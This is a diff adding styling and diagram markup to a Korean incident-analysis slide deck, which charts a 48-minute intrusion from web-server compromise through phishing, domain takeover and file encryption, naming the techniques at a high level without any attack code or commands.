+.slide:not(.p05) .bp:after{content:"BOARDED";position:absolute;right:20px;top:205px;font:800 17px/1 "PretendardSub",Pretendard;letter-spacing:.2em;color:var(--sky);border:3px solid var(--sky);border-radius:8px;padding:8px 12px;transform:rotate(-12deg) scale(1.8);opacity:0;pointer-events:none}
+.slide.tear.slide:not(.p05) .bp:after{animation:bpStamp .35s .5s cubic-bezier(.3,1.6,.5,1) forwards}.slide.tear.slide:not(.p05) .bp:nth-child(2):after{animation-delay:.62s}.slide.tear.slide:not(.p05) .bp:nth-child(3):after{animation-delay:.74s}
+@keyframes bpStamp{to{opacity:.92;transform:rotate(-12deg) scale(1)}}
+.hint{position:fixed;right:14px;bottom:10px;font-size:12px;color:#5B708999}
+/* 보고서 사진 눌러서 확대: img[data-zoom] (AI 파트 제외). 아직 안 나타난 단계(.f) 사진은 클릭을 넘김으로 보낸다 */
+.slide:not(.p05) img[data-zoom]{cursor:zoom-in}.slide:not(.p05) .f:not(.show) img[data-zoom]{pointer-events:none}
+#zoomv{position:fixed;inset:0;z-index:100;display:none;flex-direction:column;align-items:center;justify-content:center;gap:8px;padding:16px;background:rgba(246,250,253,.97);cursor:zoom-out}
+#zoomv.on{display:flex}
+#zoomv img{max-width:100%;max-height:calc(100vh - 62px);object-fit:contain}
+#zoomv div{max-width:100%;font-size:14px;color:var(--mute);white-space:nowrap;overflow:hidden;text-overflow:ellipsis}
+@media print{#zoomv{display:none!important}}
+/* 작업용 장 바로 가기(목차 버튼 · M). 전체 화면과 인쇄에서는 버튼이 없다 */
+#tocb,#toc{position:fixed;right:10px;border:1px solid var(--line);background:#fff;font-family:inherit;color:var(--navy)}
+#tocb{bottom:32px;padding:.35em .6em;border-radius:.6em;font-size:min(12px,.95vw,1.7vh);line-height:1.3;opacity:.6;cursor:pointer}
+#tocb:hover,#tocb[aria-expanded=true]{opacity:1}
+#toc{bottom:64px;width:min(780px,calc(100vw - 20px));max-height:calc(100vh - 74px);overflow:auto;padding:14px 16px 6px;border-radius:12px;box-shadow:0 10px 24px #12355b22;outline:none}
+#toc[hidden]{display:none}
+#toc>div{columns:3 200px;column-gap:16px}
+#toc section{break-inside:avoid;padding-bottom:10px}
+#toc b{display:block;padding:2px 6px;font-size:13px}
+#toc a{display:flex;gap:8px;padding:2px 6px;border-radius:6px;font-size:13px;line-height:1.4;color:var(--ink);text-decoration:none}
+#toc a span{flex:none;width:18px;color:var(--mute);text-align:right}
+#toc a:hover{background:var(--bg)}#toc a[aria-current]{background:var(--sky3);color:var(--navy);font-weight:700}
+html:fullscreen #tocb,body:has(#zoomv.on,#pm.on,#gm.on,#ndm.on) #tocb{display:none}
+@media (display-mode:fullscreen){#tocb{display:none}}
+@media print{#tocb,#toc{display:none!important}}
+</style>
+</head>
+<body>
+<div id="stage">
+ <div id="route"><span class="code from">12/02</span><div class="track"></div><div class="done"></div>
+  <svg class="plane" viewBox="0 0 24 24"><path fill="#3BA0DA" d="M21 16v-2l-8-5V3.5a1.5 1.5 0 0 0-3 0V9l-8 5v2l8-2.5V19l-2 1.5V22l3.5-1 3.5 1v-1.5L13 19v-5.5z" transform="rotate(90 12 12)"/></svg>
+  <span class="code to">12/28</span></div>
+
+<!--PART-->
+<style>
+/* 03 분석 (보고서 2026-12-22 받은 본, storyboard/content-03.md). 이 파트 CSS는 .p03 안에서만 쓴다 */
+.slide.p03{font-variant-ligatures:no-contextual}
+.slide.p03.p03-col{display:flex;flex-direction:column}
+.slide.p03 h2.p03-h{margin-bottom:12px}
+.p03 .p03-key{font-size:19px;font-weight:700;color:var(--navy);line-height:1.45;margin-bottom:14px;word-break:keep-all}
+.p03 .p03-body{flex:1;min-height:0;display:grid;grid-template-columns:var(--fc,380px) minmax(0,1fr);gap:18px}
+.p03 .p03-facts{background:#fff;border:1px solid var(--line);border-radius:16px;padding:12px 18px;box-shadow:0 6px 20px #12355b0d;overflow:hidden;min-height:0}
+.p03 .p03-facts .k{font-size:13px;letter-spacing:.16em;color:var(--sky);font-weight:800;margin:2px 0 2px}
+.p03 .p03-tl{list-style:none}
+.p03 .p03-tl li{display:flex;gap:10px;font-size:15px;line-height:1.42;color:var(--ink);padding:5px 0;border-bottom:1px dashed var(--line);word-break:keep-all}
+.p03 .p03-tl li:last-child{border-bottom:0}
+.p03 .p03-tl li>b{flex:none;min-width:72px;font:700 13px/1.65 ui-monospace,Consolas,monospace;color:var(--navy)}
+.p03 .p03-tl li>b.h{min-width:42px;font:800 12px/1.8 "PretendardSub",Pretendard;color:var(--sky)}
+.p03 .p03-tl small{display:block;font-size:13px;color:var(--mute)}
+.p03 .p03-tl small.i{display:inline;margin-left:4px}
+.p03 .p03-tl.d li{padding:3px 0}
+.p03 code{font:13px/1.4 ui-monospace,Consolas,monospace;color:var(--navy);word-break:break-all}
+.p03 .p03-ioc{margin-top:6px;padding:7px 10px;border-radius:10px;background:var(--alert2);font-size:13px;color:var(--ink);line-height:1.45;word-break:break-all}
+.p03 .p03-ioc b{color:var(--alert);font-size:12px;letter-spacing:.12em;margin-right:6px}
+.p03 .p03-note{margin-top:6px;font-size:13px;color:var(--mute);line-height:1.45;word-break:keep-all}
+.p03 .p03-shots{display:grid;gap:10px;min-height:0;min-width:0;grid-template-columns:1fr 1fr;grid-template-rows:repeat(2,minmax(0,1fr))}
+.p03 .p03-shots.g2{grid-template-columns:1fr}
+.p03 .p03-shots.g3>figure:first-child{grid-column:1/3}
+.p03 .p03-shots.g3b>figure:last-child{grid-column:1/3}
+.p03 figure.p03-fig,.p03 .p03-shots figure{display:flex;flex-direction:column;min-height:0;min-width:0;background:#fff;border:1px solid var(--line);border-radius:12px;padding:6px 6px 4px}
+.p03 figure.p03-fig img,.p03 .p03-shots img{flex:1;min-height:0;width:100%;object-fit:contain}
+.p03 figure.p03-fig figcaption,.p03 .p03-shots figcaption{flex:none;font-size:12px;color:var(--mute);padding-top:3px;white-space:nowrap;overflow:hidden}
+.p03 .p03-src{flex:none;margin-top:10px;font-size:13px;color:var(--mute);line-height:1.5;white-space:nowrap}
+.p03 .p03-src b{color:var(--navy);margin-right:6px}
+/* 공격 항로 (보고서 assets/report/2-attack-path.png를 옮긴 그림). .f 9개(화살표)가 순서대로 켜지고, 상자·국면·시간줄은 :has()로 그 상태를 따라간다 */
+.p03 .p03-map{position:relative;height:478px}
+.p03 .p03-map .c1{--c:#2a5c84;--t:#1e3a5f;--g:#f7f9fc;--e:#d7dee8;--x:#bfcfde;--w:#e8f0f7}
+.p03 .p03-map .c2{--c:#7a552e;--t:#5c3f22;--g:#f9f8f6;--e:#d9d4ce;--x:#d9d3ca;--w:#f1ebe3}
+.p03 .p03-map .c3{--c:#2a6363;--t:#1f4b4c;--g:#f6fafa;--e:#cddddd;--x:#c5dada;--w:#e4f0f0}
+.p03 .p03-map .c4{--c:#b91c1c;--t:#991b1b;--g:#fcf6f6;--e:#e5caca;--x:#e7c8c8}
+.p03 .p03-map>*{position:absolute}
+.p03 .p03-dt{left:0;top:0;height:28px;padding:0 14px;border:1px solid #d6dee8;border-radius:14px;background:#f1f5f9;font-size:15px;line-height:26px;font-weight:700;color:#0f2942;white-space:nowrap}
+.p03 .p03-lg{right:24px;top:0;display:flex;gap:30px;font-size:14px;line-height:28px;font-weight:700;color:#334155;white-space:nowrap}
+.p03 .p03-lg span:before,.p03 .p03-ph:after{content:"";display:inline-block;width:9px;height:9px;border-radius:50%;background:var(--c);margin-right:6px}
+.p03 .p03-ph{top:36px;height:335px;border:1px solid var(--e);border-radius:9px;background:var(--g);overflow:hidden;font-size:15px;line-height:42px;font-weight:800;color:var(--t);white-space:nowrap;display:flex;align-items:baseline}
+.p03 .p03-ph:before{content:"";position:absolute;left:0;right:0;top:0;height:4px;background:var(--c)}
+.p03 .p03-ph:after{order:-1;align-self:flex-start;margin-top:17px}
+.p03 .p03-bx{display:flex;flex-direction:column;align-items:center;justify-content:center;gap:5px;background:#fff;border:1px solid var(--x);border-radius:8px;text-align:center;white-space:nowrap}
+.p03 .p03-bx svg{flex:none;width:23px;height:23px;fill:none;stroke:#0d2a42;stroke-width:1;stroke-linecap:round;stroke-linejoin:round}
+.p03 .p03-bx .a{stroke:var(--c)}
+.p03 .p03-bx b{display:block;font-size:17px;line-height:21px;font-weight:800;color:#0d2a42}
+.p03 .p03-bx.l1 b{font-size:16px;letter-spacing:-.02em}
+.p03 .p03-bx.l1,.p03 .p03-bx.l4,.p03 .p03-bx.l6{gap:8px}
+.p03 .p03-bx small{display:block;font-size:14px;line-height:19px;font-weight:500;color:#63758b}
+.p03 .p03-bx u{display:block;font-size:14px;line-height:19px;font-weight:700;color:var(--c);text-decoration:none}
+.p03 .p03-bx i{display:block;margin:3px auto 0;border-radius:11px;background:var(--w);font:700 14px/22px "PretendardSub",Pretendard;letter-spacing:-.02em;color:var(--t)}
+.p03 .p03-bx.h{flex-direction:row;justify-content:flex-start;gap:12px;padding-left:15px;text-align:left}
+.p03 .p03-bx.h svg{width:26px;height:26px;stroke:var(--c)}
+.p03 .p03-bx.h b{line-height:25px}
+.p03 .p03-bx.h u{font-size:15px;line-height:21px}
+.p03 .p03-ar{left:0;top:0;width:1112px;height:371px;overflow:visible;pointer-events:none}
+.p03 .p03-ar path{fill:none;stroke:var(--c);stroke-width:2;stroke-dasharray:1;stroke-dashoffset:1}
+.p03 .p03-ar path.h{fill:var(--c);stroke:none;opacity:0}
+.p03 .p03-ar circle{fill:#fff;stroke:var(--c);stroke-width:1.6}
+.p03 .p03-ar rect{fill:#fff;stroke:#becede}
+.p03 .p03-ar text{font:700 14px "PretendardSub",Pretendard;fill:var(--t)}
+.p03 .p03-ar .c{fill:var(--c);font-weight:800;text-anchor:middle}
+.p03 .p03-ar .m{text-anchor:middle}
+.p03 .p03-ar .n{letter-spacing:-.05em}
+.p03 .p03-ar .m.n{letter-spacing:-.07em}
+.slide.p03 .p03-ar .f{transform:none;transition:opacity .2s}
+.p03 .p03-ar .show path{stroke-dashoffset:0;transition:stroke-dashoffset .6s ease}
+.p03 .p03-ar .show path.d2{transition-delay:.5s}
+.p03 .p03-ar .show path.h{opacity:1;transition:opacity .15s .5s}
+.p03 .p03-ar .show path.h.d2{transition-delay:1s}
+.p03 .p03-tm{left:0;top:379px;width:1112px;height:99px;border-radius:9px;overflow:hidden}
+.p03 .p03-tm:after{content:"";position:absolute;inset:0;border:1px solid #d7dee8;border-radius:9px}
+.p03 .p03-tm>*{position:absolute;top:0}
+.p03 .p03-tm .bg{height:100%;background:var(--g)}
+.p03 .p03-tm .bg+.bg{border-left:1px solid #dce4ea}
+.p03 .p03-tm svg{left:0;width:1112px;height:99px;fill:none;stroke-width:3}
+.p03 .p03-tm path{stroke:var(--c)}
+.p03 .p03-tm ol{left:0;list-style:none}
+.p03 .p03-tm li{position:absolute;top:4px;width:120px;margin-left:-60px;text-align:center;white-space:nowrap}
+.p03 .p03-tm li:before{content:"";position:absolute;left:45px;top:0;width:30px;height:30px;border-radius:50%;background:#fff}
+.p03 .p03-tm i{position:relative;display:block;width:26px;height:26px;margin:2px auto 5px;border-radius:50%;background:var(--c);color:#fff;font:800 15px/26px "PretendardSub",Pretendard}
+.p03 .p03-tm span{display:block;font-size:16px;line-height:20px;font-weight:800;color:var(--t)}
+.p03 .p03-tm b{display:block;font-size:15px;line-height:18px;font-weight:700;letter-spacing:-.02em;color:#0f2942}
+.p03 .p03-tm em{font-style:normal;color:var(--t)}
+.p03 .p03-ph,.p03 .p03-bx,.p03 .p03-tm li div,.p03 .p03-tm g{opacity:.4;transition:opacity .45s ease}
+.p03 .p03-map:has(.s1.show) .l1,.p03 .p03-map:has(.s2.show) .l2,.p03 .p03-map:has(.s3.show) .l3,.p03 .p03-map:has(.s4.show) .l4,.p03 .p03-map:has(.s5.show) .l5,.p03 .p03-map:has(.s6.show) .l6,.p03 .p03-map:has(.s7.show) .l7,.p03 .p03-map:has(.s8.show) .l8,.p03 .p03-map:has(.s9.show) .l9{opacity:1}
+@media print{
+.slide.p03 .p03-map *{opacity:1!important;transition:none!important}
+.slide.p03 .p03-ar path{stroke-dashoffset:0!important}}
+/* 한 번에 사건 하나, 증거 하나: <div class="p03-body p03-focus">. 사건 li와 사진 figure를 같은 순서로 같은 수만큼 둔다(최대 6개). 2번째부터 li에 .f.
+   사진에서 보일 범위는 img의 --v:inset(위 오른쪽 아래 왼쪽). 기본 모양은 인쇄·?all용(모두 펼침)이고, 화면용은 @media screen에만 있다 */
+.slide.p03 .p03-key:has(+.p03-focus){font-size:20px;text-wrap:balance}
+.slide.p03 .p03-focus{--fc:var(--fp,490px)}
+.slide.p03 .p03-focus+.p03-src,.slide.p03 .p03-focus figcaption{font-size:14px;white-space:normal;word-break:keep-all;text-wrap:balance}
+.p03 .p03-ev,.p03 .p03-ev ul{list-style:none}
+.slide.p03 .p03-ev>li{opacity:1;transform:none;display:grid;grid-template-columns:76px 1fr;column-gap:10px;padding:3px 0;border-bottom:1px dashed var(--line);color:var(--navy);word-break:keep-all}
+.slide.p03 .p03-ev>li:last-child{border-bottom:0}
+.p03 .p03-ev>li>b{font:700 16px/24px ui-monospace,Consolas,monospace}
+.p03 .p03-ev>li>strong{font-size:16px;line-height:24px;font-weight:700;text-wrap:balance}
+.p03 .p03-ev ul{grid-column:1/3}
+.p03 .p03-ev ul li{font-size:15px;line-height:20px;color:var(--ink)}
+.p03 .p03-ev ul b{font:700 15px/20px ui-monospace,Consolas,monospace;color:var(--navy)}
+.slide.p03 .p03-focus .p03-ev b.h{font-family:"PretendardSub",Pretendard}
+.p03 .p03-ev:has(>li>b>br)>li{grid-template-columns:86px 1fr!important}
+.p03 .p03-focus code,.p03 .p03-focus .p03-ev ul b{font-family:ui-monospace,Consolas,"PretendardSub",Pretendard,monospace}
+.p03 .p03-focus code{font-size:15px;word-break:keep-all;overflow-wrap:anywhere}
+.p03 .p03-focus .p03-ioc code{display:inline-block}
+.p03 .p03-focus .p03-ioc{flex:none;font-size:15px}
+.p03 .p03-focus .p03-ioc b{font-size:14px}
+/* .dense: 사건이 많아 인쇄·?all에서 넘칠 때. 보조 줄을 제목에 이어 흘려 쓴다(화면은 아래 @media screen이 되돌린다) */
+.slide.p03 .dense .p03-ev>li{display:block;padding:2px 0;font-size:15px;line-height:21px}
+.p03 .dense .p03-ev>li>:is(b,strong),.p03 .dense .p03-ev ul li{margin-right:8px}
+.p03 .dense .p03-ev ul,.p03 .dense .p03-ev ul li{display:inline}
+.p03 .dense .p03-shots{grid-template-rows:repeat(3,minmax(0,1fr))}
+.p03 .dense img{object-view-box:var(--v)}
+.p03-all .slide.p03 .p03-focus.dense figcaption{font-size:12px}
+@media print{.slide.p03 .p03-focus.dense figcaption{font-size:12px}}
+.p03 .p03-sum{border-top:1px solid var(--line);padding-top:6px;font-size:15px;line-height:22px;font-weight:700;color:var(--navy);word-break:keep-all}
+.p03 .p03-sum b{color:var(--alert)}
+@media screen{
+:root:not(.p03-all) .p03 .p03-focus{--fc:var(--fs,400px)}
+:root:not(.p03-all) .p03 .p03-focus .p03-facts{padding:12px 16px 12px 0}
+:root:not(.p03-all) .p03 .p03-ev{height:100%;display:flex;flex-direction:column;justify-content:space-between}
+:root:not(.p03-all) .p03 .p03-ev>li{padding:9px 0 9px 14px;border-left:4px solid transparent;border-bottom:0;color:var(--mute);transition:color .25s,border-color .25s}
+:root:not(.p03-all) .p03 .p03-focus .p03-ev>li{display:grid}
+:root:not(.p03-all) .p03 .p03-ev>li>b{font-size:17px;line-height:26px}
+:root:not(.p03-all) .p03 .p03-ev>li>strong{font-size:19px;line-height:26px}
+:root:not(.p03-all) .p03 .p03-ev>li>*{opacity:.8;transition:opacity .25s}
+:root:not(.p03-all) .p03 .p03-ev ul{display:none;margin-top:6px}
+:root:not(.p03-all) .p03 .p03-ev ul li{display:list-item;line-height:21px;padding:1px 0}
+:root:not(.p03-all) .p03 .p03-ev>li:is(:first-child,.show):not(:has(+.show)){color:var(--navy);border-left-color:var(--sky)}
+:root:not(.p03-all) .p03 .p03-ev>li:is(:first-child,.show):not(:has(+.show))>*{opacity:1}
+:root:not(.p03-all) .p03 .p03-ev>li:is(:first-child,.show):not(:has(+.show))>ul{display:block}
+:root:not(.p03-all) .p03 .p03-focus .p03-shots{grid-template:minmax(0,1fr)/minmax(0,1fr)}
+:root:not(.p03-all) .p03 .p03-focus figure{grid-area:1/1;transition:opacity .25s,visibility .25s}
+:root:not(.p03-all) .p03 .p03-focus img{object-view-box:var(--v)}
+:root:not(.p03-all) .p03 .p03-focus:not(:has(.p03-ev>li:nth-child(2).show)) figure:nth-child(2),
+:root:not(.p03-all) .p03 .p03-focus:not(:has(.p03-ev>li:nth-child(3).show)) figure:nth-child(3),
+:root:not(.p03-all) .p03 .p03-focus:not(:has(.p03-ev>li:nth-child(4).show)) figure:nth-child(4),
+:root:not(.p03-all) .p03 .p03-focus:not(:has(.p03-ev>li:nth-child(5).show)) figure:nth-child(5),
+:root:not(.p03-all) .p03 .p03-focus:not(:has(.p03-ev>li:nth-child(6).show)) figure:nth-child(6){opacity:0;visibility:hidden}
+:root:not(.p03-all) .p03 .p03-focus.dense .p03-ev ul{margin-top:4px}
+:root:not(.p03-all) .p03 .p03-focus.dense .p03-ev ul li{padding:0}
+/* 사건이 2개뿐인 장: 왼쪽을 좁히고 글자를 키운다 */
+:root:not(.p03-all) .p03 .p03-focus:not(:has(.p03-ev>li:nth-child(3))){--fc:var(--fs,370px)}
+:root:not(.p03-all) .p03 .p03-focus:not(:has(.p03-ev>li:nth-child(3))) .p03-ev>li>strong{font-size:20px}
+:root:not(.p03-all) .p03 .p03-focus:not(:has(.p03-ev>li:nth-child(3))) .p03-ev ul li{font-size:16px;line-height:23px;padding:2px 0}
+:root:not(.p03-all) .p03 .p03-focus.tight .p03-ev>li{padding-top:5px;padding-bottom:5px}
+:root:not(.p03-all) .p03 .p03-focus.tight:not(:has(.p03-ev>li:nth-child(3))) .p03-ev ul li{font-size:15px;line-height:21px;padding:1px 0}
+:root:not(.p03-all) .p03 .p03-facts:has(>.p03-sum){display:flex;flex-direction:column}
+:root:not(.p03-all) .p03 .p03-facts:has(>.p03-sum) .p03-ev{flex:1;min-height:0}
+:root:not(.p03-all) .p03 .p03-sum{margin-left:18px;letter-spacing:-.03em;white-space:nowrap}}
+/* 표 */
+.p03 .p03-tbl{width:100%;border-collapse:separate;border-spacing:0;background:#fff;border:1px solid var(--line);border-radius:14px;overflow:hidden;font-size:13px;table-layout:fixed}
+.p03 .p03-tbl th{background:var(--navy);color:#fff;font-size:12px;letter-spacing:.14em;text-align:left;padding:6px 10px;font-weight:700}
+.p03 .p03-tbl td{padding:3px 10px;border-top:1px solid var(--line);color:var(--ink);vertical-align:top;line-height:1.4;word-break:keep-all}
+.p03 .p03-tbl td.m{font:12px/1.35 ui-monospace,Consolas,monospace;color:var(--navy);word-break:break-all}
+.p03 .p03-tbl td.t{font-weight:700;color:var(--navy);white-space:nowrap}
+.p03 .p03-tbl td.g{font-weight:800;color:var(--sky);font-size:12px;letter-spacing:.1em;background:var(--sky3)}
+.p03 .p03-tbl td.s{font-size:12px;color:var(--mute)}
+/* 악성코드 운송장 */
+.p03 .p03-mal{flex:1;min-height:0;display:grid;grid-template-columns:540px minmax(0,1fr);gap:18px}
+.slide.p03 .awb .body div.w{grid-column:1/3}
+.slide.p03 .awb .body{grid-template-columns:1fr}
+.slide.p03 .awb .body div{padding:4px 16px;border-right:0}
+.slide.p03 .awb .name i{font:700 14px/1 "PretendardSub",Pretendard;font-style:normal;color:var(--mute);margin-left:8px}
+.slide.p03 .awb .body div.w{display:flex;gap:10px;align-items:baseline}
+.slide.p03 .awb .body div.w small{flex:none;width:62px;margin:0}
+.slide.p03 .awb .body div.w.s{display:block}
+.slide.p03 .awb .body div.w.s small{margin-bottom:2px}
+.slide.p03 .awb .name{padding:10px 16px 6px;font-size:24px}
+.slide.p03 .awb b{font-size:14.5px}
+.slide.p03 .awb b.c{font:12.5px/1.4 ui-monospace,Consolas,monospace;word-break:break-all}
+.slide.p03 .awb .bar{height:14px;margin:6px 16px 8px}
+/* 영향 */
+.p03 .p03-imp .card{padding:12px 18px}
+.p03 .p03-imp .card .k{margin-bottom:8px}
+.p03 .p03-imp .bars .b{margin-bottom:8px}
+.p03 .p03-imp .big{font-size:40px}
+.p03 .p03-imp .card p{font-size:15px;line-height:1.5}
+.p03 .p03-imp ul{list-style:none}
+.p03 .p03-imp li{font-size:15px;color:var(--ink);line-height:1.4;padding:2px 0 2px 14px;position:relative;word-break:keep-all}
+.p03 .p03-imp li:before{content:"";position:absolute;left:2px;top:11px;width:6px;height:6px;border-radius:50%;background:var(--sky2)}
+/* 타임라인 */
+.p03 .board.p03-board .row{height:27px;font-size:15px}
+.p03 .board.p03-board .hd{height:34px}
+</style>
+ <section class="slide photo p03" data-title="간지 · 분석" data-key="p03-divider" style="background-image:url(../assets/photo/photo-analysis.jpg)"><div class="in">
+  <div class="sn">05</div><div class="eyebrow">Analysis</div><h1>9번의 경유,<br><em>공격 항로</em>를<br>추적하다</h1><p class="lead">2026-12-10 18:02:01 ~ 18:50:12 (약 48분)<br>웹 서버 침투로 시작해, 사칭 메일로 업무 PC를 감염시키고, 파일 암호화 및 RDP 종료까지 약 48분이 걸린다.</p></div></section>
+
+ <!-- 7 분석: 공격 흐름 (보고서 2장) -->
+ <section class="slide p03" data-title="분석 · 공격 흐름" data-key="p03-flow">
+  <div class="eyebrow">05 · Analysis · 4 Phases · 9 Steps</div><h2 class="p03-h" style="margin-bottom:6px">공격 <em>항로</em> 재구성</h2>
+  <div class="p03-map" id="p03-map">
+   <div class="p03-dt">2026-12-10 18:02~18:50 KST (약 48분)</div>
+   <div class="p03-lg"><span class="c1">초기 침투</span><span class="c2">내부 거점</span><span class="c3">권한 상승</span><span class="c4">확산 · 암호화</span></div>
+   <div class="p03-ph c1 l1" style="left:0px;width:303.8px;padding-left:11.3px">PHASE 1 · 초기 침투</div>
+   <div class="p03-ph c2 l3" style="left:310.6px;width:334.9px;padding-left:11.3px">PHASE 2 · 내부 거점</div>
+   <div class="p03-ph c3 l6" style="left:652.3px;width:162.1px;padding-left:7.9px">PHASE 3 · 권한 상승</div>
+   <div class="p03-ph c4 l7" style="left:821.2px;width:290.8px;padding-left:11.3px">PHASE 4 · 확산 · 암호화</div>
+   <div class="p03-bx c1 l1" style="left:5.6px;top:104.2px;width:86.4px;height:95.2px"><svg viewBox="4 4 16 16"><path fill="#dfe6ef" d="M7.3 12h9.4a1 1 0 0 1 1 1v4.8H6.3V13a1 1 0 0 1 1-1z"/><path d="M4.6 17.9h14.8M7.8 12V9.4a4.2 4.7 0 0 1 8.4 0V12M9.2 11.8c.6-1.3 5-1.3 5.6 0"/><circle cx="12" cy="8.4" r="1.7"/><path d="M12 14.9v.01"/></svg><div><b>외부 공격자</b><small>Kali</small></div></div>
+   <div class="p03-bx c1 l1" style="left:149.1px;top:87.3px;width:149.1px;height:122.7px"><svg viewBox="4 4 16 16"><rect x="5.2" y="4.6" width="13.8" height="4" rx="1"/><rect x="5.2" y="9.6" width="13.8" height="4" rx="1"/><rect x="5.2" y="14.6" width="13.8" height="4" rx="1"/><path d="M13.8 6.6h2.8M13.8 11.6h2.8M13.8 16.6h2.8M7.7 6.6v.01M7.7 11.6v.01M7.7 16.6v.01"/></svg><div><b>skylogis-web-ec2</b><small>10.30.20.10</small><i style="width:136.7px">C2 콜백 :1389·:4444</i></div></div>
+   <div class="p03-bx c1 l2" style="left:154.7px;top:259.8px;width:137.8px;height:100.7px"><svg viewBox="4 4 16 16"><ellipse cx="11.8" cy="7.2" rx="5.8" ry="2.2"/><path d="M6 7.2v9.2c0 .8 2.6 1.4 5.8 1.4s5.8-.6 5.8-1.4V7.2M6 10.8c1 1 10.6 1 11.6 0M6 13.9c1 1 10.6 1 11.6 0"/></svg><div><b>SKY-DB01</b><small>10.20.30.20</small><u>DB 조회</u></div></div>
+   <div class="p03-bx c2 l4" style="left:489.6px;top:78.1px;width:135.5px;height:89.2px"><svg viewBox="4 4 16 16"><rect fill="#f8fafc" x="4.7" y="5.7" width="15.2" height="12.4" rx="1.5"/><path d="M4.7 8.9h15.2M7.7 11.9l2.5 1.9-2.5 1.9M11.3 15.5h4.5M6.9 7.3v.01M8.5 7.3v.01"/></svg><div><b>공격자 C2</b><small>10.30.10.20</small></div></div>
+   <div class="p03-bx c2 l3" style="left:328.7px;top:250.6px;width:117.5px;height:109.8px"><svg viewBox="4 4 16 16"><rect x="4.8" y="5.5" width="12.2" height="4" rx=".8"/><path d="M10.7 14.5H5.6a.8.8 0 0 1-.8-.8v-2.4a.8.8 0 0 1 .8-.8h10.6a.8.8 0 0 1 .8.8v1"/><path class="a" d="M7 7.5v.01M7 12.5v.01"/><rect class="a" fill="#f5f0ea" x="10.7" y="12.4" width="8.4" height="6.4" rx="1"/><path class="a" d="M11.2 12.9l3.7 3 3.7-3"/></svg><div><b>SKY-DC01</b><small>메일 서버 :25</small><i style="width:97.1px">무인증 접수</i></div></div>
+   <div class="p03-bx c2 l3" style="left:489.6px;top:250.6px;width:135.5px;height:109.8px"><svg viewBox="4 4 16 16"><rect fill="#f8fafc" x="5.2" y="5.7" width="14.3" height="10.3" rx="1.2"/><path d="M5.2 13.6h14.3M12.3 16v2.5M9.5 18.5h5.5"/></svg><div><b>SKY-PC01</b><small>10.20.20.10</small><i style="width:94.3px">EMP-014</i></div></div>
+   <div class="p03-bx c3 l6" style="left:664.7px;top:160.5px;width:142.9px;height:117.6px"><svg viewBox="4 4 16 16"><rect fill="#f8fafc" x="5.2" y="5.5" width="9.1" height="13" rx="1"/><path d="M7.1 8.7h5.5M7.1 10.9h4.5"/><path class="a" d="M8 15.4v.01"/><path class="a" fill="#e4f0f0" d="M15.4 9.7l3.6 1.4v3.3c0 2.4-1.6 4-3.6 4.9-2-.9-3.6-2.5-3.6-4.9v-3.3z"/><path class="a" d="M13.9 14.4l1.2 1.1 2-2.3"/></svg><div><b>SKY-DC01</b><small>도메인 장악</small><i style="width:131px">Kerberoast · PtH</i></div></div>
+   <div class="p03-bx c4 l7 h" style="left:857.9px;top:85.9px;width:244.5px;height:73.7px"><svg viewBox="3.5 3.5 17.5 17.5"><circle cx="11.1" cy="11.7" r="7.3"/><path d="M3.8 11.7h14.6"/><ellipse cx="11.1" cy="11.7" rx="3.3" ry="7.3"/><path fill="#fbe9e9" d="M16.1 13l4.4 7.2h-8.8z"/><path d="M16.1 15.6v1.9M16.1 18.9v.01"/></svg><div><b>skylogis-web-ec2</b><u>워터링 홀 변조</u></div></div>
+   <div class="p03-bx c4 l8 h" style="left:857.9px;top:182.4px;width:244.5px;height:73.7px"><svg viewBox="3.5 3.5 17.5 17.5"><rect fill="#fcf3f3" x="6" y="10" width="12.2" height="9.5" rx="1.3"/><path d="M8.6 10V7.7a3.5 3.5 0 0 1 7 0V10M12.1 14v2.7"/><circle cx="12.1" cy="13.9" r=".5"/></svg><div><b>SKY-DC01</b><u>Finance 1개 암호화</u></div></div>
+   <div class="p03-bx c4 l9 h" style="left:857.9px;top:279px;width:244.5px;height:73.7px"><svg viewBox="3.5 3.5 17.5 17.5"><path fill="#fcf3f3" d="M12.7 18.2H5a1.2 1.2 0 0 1-1.2-1.2V6.7A1.2 1.2 0 0 1 5 5.5h4.6l1.7 2.2h6.3a1.2 1.2 0 0 1 1.2 1.2v3.8"/><rect fill="#fbe9e9" x="12.7" y="12.7" width="7" height="6" rx=".9"/><path d="M14.5 12.7v-1.3a1.7 1.7 0 0 1 3.4 0v1.3M16.2 15.7v.01"/></svg><div><b>SKY-FS01 · PC01</b><u>100개 암호화</u></div></div>
+   <svg class="p03-ar" viewBox="0 0 1112 371">
+     <g class="f s1 c1"><path pathLength="1" d="M92.1 151.3L142 151.3"/><path class="h" d="M148 151.3L139 147.1L141.4 151.3L139 155.5z"/><circle cx="119.7" cy="133" r="11.5"/><text class="c" x="119.7" y="138">1</text><text class="m n" x="120.3" y="173.7">ALB :443</text></g>
+     <g class="f s2 c1"><path pathLength="1" d="M223.6 209.9L223.6 252.9"/><path class="h" d="M223.6 258.9L227.8 249.9L223.6 252.3L219.4 249.9z"/><circle cx="223.6" cy="232.8" r="11.5"/><text class="c" x="223.6" y="237.8">2</text><rect x="241.1" y="223.2" width="45.7" height="21" rx="10.5"/><text class="m" x="264" y="238.7">VPN</text></g>
+     <g class="f s3 c2"><path pathLength="1" d="M298.2 151.3L310.3 151.3Q316.3 151.3 316.3 157.3L316.3 299.6Q316.3 305.6 322.3 305.6L321.6 305.6"/><path class="h" d="M327.6 305.6L318.6 301.4L321 305.6L318.6 309.8z"/><circle cx="316.3" cy="226.8" r="11.5"/><text class="c" x="316.3" y="231.8">3</text><path class="d2" pathLength="1" d="M446.2 305.6L482.5 305.6"/><path class="h d2" d="M488.5 305.6L479.5 301.4L481.9 305.6L479.5 309.8z"/><circle cx="467.1" cy="286.3" r="11.5"/><text class="c" x="467.1" y="291.3">3</text></g>
+     <g class="f s4 c2"><path pathLength="1" d="M532 250.6L532 174.3"/><path class="h" d="M532 168.3L527.8 177.3L532 174.9L536.2 177.3z"/><circle cx="476.1" cy="208.5" r="11.5"/><text class="c" x="476.1" y="213.5">4</text><text class="n" x="491.9" y="213.5">C2 셸</text></g>
+     <g class="f s5 c2"><path pathLength="1" d="M554.6 167.3L554.6 243.7"/><path class="h" d="M554.6 249.7L558.8 240.7L554.6 243.1L550.4 240.7z"/><circle cx="571" cy="208.5" r="11.5"/><text class="c" x="571" y="213.5">5</text><text class="n" x="585.6" y="213.5">RDP·도구</text></g>
